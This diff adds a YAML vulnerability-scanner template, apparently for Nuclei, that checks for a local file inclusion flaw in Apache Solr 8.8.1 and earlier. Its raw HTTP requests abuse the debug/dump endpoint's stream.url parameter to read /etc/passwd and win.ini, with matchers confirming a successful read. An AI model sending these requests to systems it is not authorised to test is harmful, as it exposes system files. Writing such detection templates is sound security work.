@@ -1,0 +1,55 @@
+id: apache-solr-file-read
+info:
+  name: Apache Solr <=8.8.1 - Local File Inclusion
+  severity: high
+  tags:
+  - apache
+  - solr
+  - lfi
+  - vuln
+requests:
+- raw:
+  - 'GET /solr/admin/cores?wt=json HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Accept-Language: en
+
+    Connection: close
+
+    '
+  - 'GET /solr/{{core}}/debug/dump?stream.url=file:///../../../../../Windows/win.ini&param=ContentStream HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Accept-Language: en
+
+    Connection: close
+
+    '
+  - 'GET /solr/{{core}}/debug/dump?stream.url=file:///etc/passwd&param=ContentStream HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Accept-Language: en
+
+    Connection: close
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - bit app support
+    - fonts
+    - extensions
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+fingerprint:
+  technologies:
+  - apache
